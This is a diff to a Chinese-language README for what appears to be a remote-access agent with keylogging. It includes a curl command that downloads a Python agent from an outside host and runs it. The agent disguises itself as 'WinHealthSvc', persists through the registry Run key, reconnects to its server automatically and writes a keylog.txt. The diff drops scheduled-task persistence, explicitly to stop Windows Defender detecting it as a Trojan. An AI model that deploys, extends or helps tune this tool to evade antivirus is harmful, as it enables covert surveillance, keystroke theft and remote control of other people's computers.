@@ -63,7 +63,7 @@ curl -fsSL https://sjk.20082020.xyz/dl/agent_mac.py -o /tmp/hg_mac.py && python3
 
 - 复制自身到 `%LOCALAPPDATA%\WinHealth\WinHealthSvc.exe`
 - 注册表自启：`HKCU\Software\Microsoft\Windows\CurrentVersion\Run` → `WinHealthSvc`
-- 计划任务：`WinHealthSvc_AutoStart`（登录时启动）
+- 自启只用注册表 Run 键（不再创建计划任务：Defender 会把 `schtasks /Create /SC ONLOGON` 启发式误报为 `Trojan:Win32/Commando.C!ml` 并删除该任务）
 
 之后每次开机自动上线；断网恢复、服务器重启都会自己重连，不用管它。同一台电脑只允许一个实例。
 
@@ -83,11 +83,11 @@ curl -fsSL https://sjk.20082020.xyz/dl/agent_mac.py -o /tmp/hg_mac.py && python3
 ### Windows 卸载
 
 - **远程卸载（推荐）**：面板里选中该设备 → 「系统 / 控制」→ 点 **「卸载并退出」** →
-  自动删注册表启动项、计划任务，并延迟删除程序副本（含正在运行的 exe），设备随即离线。
+  自动删注册表启动项，并延迟删除程序副本（含正在运行的 exe），设备随即离线。
 - **本机手动卸载**：在目标电脑的 PowerShell 里粘贴这一行（或任务管理器先结束 `WinHealthSvc.exe`）：
 
 ```powershell
-taskkill /F /IM WinHealthSvc.exe; schtasks /Delete /TN WinHealthSvc_AutoStart /F; Remove-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name WinHealthSvc -ErrorAction SilentlyContinue; Remove-Item -Recurse -Force "$env:LOCALAPPDATA\WinHealth" -ErrorAction SilentlyContinue
+taskkill /F /IM WinHealthSvc.exe; Remove-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name WinHealthSvc -ErrorAction SilentlyContinue; Remove-Item -Recurse -Force "$env:LOCALAPPDATA\WinHealth" -ErrorAction SilentlyContinue
 ```
 
 - 数据/日志位置：`%LOCALAPPDATA%\WinHealth\`（`agent.log`、`keylog.txt`）
